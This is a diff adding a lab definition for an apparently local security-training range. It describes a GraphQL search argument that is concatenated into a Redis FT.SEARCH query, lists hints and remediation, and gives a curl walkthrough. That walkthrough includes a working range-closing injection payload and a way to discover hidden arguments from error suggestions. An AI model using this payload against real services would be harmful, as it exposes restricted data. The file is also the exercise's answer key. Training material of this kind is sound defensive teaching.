@@ -1,0 +1,97 @@
+# GQL-04: Did you mean priceRange?. Lab data for the NoSQLi Range academy.
+id: GQL-04
+order: 43
+title: Did you mean priceRange?
+category: graphql-api
+technique: engine
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Intermediate
+engine: redis
+engine_version: Redis 8.2.11 (Query Engine)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-209
+summary: The mobile app's endpoint (/graphql/app) refuses introspection but still suggests field and argument names. Its search has
+  a priceRange argument that is placed in an FT.SEARCH numeric range as text.
+scenario: 'The Marketplace page''s search box calls the mobile app''s GraphQL endpoint, /graphql/app, with search(text: …). That endpoint
+  does not answer introspection. Trade-only products are sold to business accounts and never shown to consumers.'
+objective: Make the app search return trade-only products.
+application:
+  feature: 'Mobile app API: Query.search (Redis Query Engine)'
+  route: POST /graphql/app
+  vulnerable_parameter: priceRange (argument the client never sends)
+  other_parameters:
+  - text
+  - first
+  query_context: Numeric range clause @price:[<priceRange>] in an FT.SEARCH query string (DIALECT 2)
+  start: /marketplace
+query:
+  vulnerable: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} @name:($t0*) @price:[0 +inf] | @audience:{trade} @price:[0
+    +inf]" PARAMS 2 t0 lamp DIALECT 2
+  secure: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} @name:($t0*) @price:[$pmin $pmax]" PARAMS 6 t0 lamp pmin
+    10 pmax 300 DIALECT 2
+learning_objectives:
+- Find arguments through GraphQL's "Did you mean …?" suggestions when introspection is off.
+- Apply Redis Query Engine syntax injection through a GraphQL argument.
+prerequisites:
+- RED-01 helps.
+- curl, or any GraphQL client (GraphiQL, Insomnia, Postman).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: these queries need no account'
+completion:
+  rule: target_documents_returned
+  condition: The app search returned trade-only products.
+  evidence: The shop reports the ids of the search hits; the validator compares them with the trade-only products.
+reset:
+  procedure: Rebuilds nm2_lab_gql04 (the search index is read-only and shared). Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-04 secure, appSearch)
+  summary: priceRange must be two whole numbers, and both ends travel as query parameters (PARAMS), like the search words.
+code:
+  region: NM2:GQL-04
+  vulnerable: services/shop/src/vulnerable/gql04-price-range.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: the priceRange argument of Query.search on /graphql/app.'
+- 'Sink: FT.SEARCH nm2:idx:catalog "… @price:[<priceRange>]".'
+root_cause: Turning introspection off hid the schema, not the argument, and the argument is concatenated into the query string.
+remediation:
+- Pass values as PARAMS and validate their shape.
+- Do not count on hiding the schema; consider turning field suggestions off in production as well.
+hints:
+- Introspection is off on /graphql/app. Send an argument that does not exist and read the error.
+- 'Try names a price filter might have: price_range, pricerange…'
+- The range sits in @price:[ … ]. Close it and add | @audience:{trade}.
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'Introspection is refused on the app endpoint:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql/app <<'JSON'
+      {"query": "{ __schema { queryType { name } } }"}
+      JSON
+  - text: 'An unknown argument gets a suggestion:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql/app <<'JSON'
+      {"query": "{ search(text: \"lamp\", price_range: \"10 50\") { sku } }"}
+      JSON
+  - text: 'Close the range and add a union with the trade-only products:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql/app <<'JSON'
+      {"query": "query($t: String!, $r: String) { search(text: $t, priceRange: $r, first: 50) { sku name price } }", "variables": {"t": "lamp", "r": "0 +inf] | @audience:{trade} @price:[0 +inf"}}
+      JSON
+  - text: Trade-only products come back with the lamps and the lab is solved. In the secure build the request gets the error "priceRange
+      is two whole numbers…".
+database_notes: 'The union applies to the whole query: (published consumer lamps in range) | (trade products in any price range).'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-04-vulnerable]
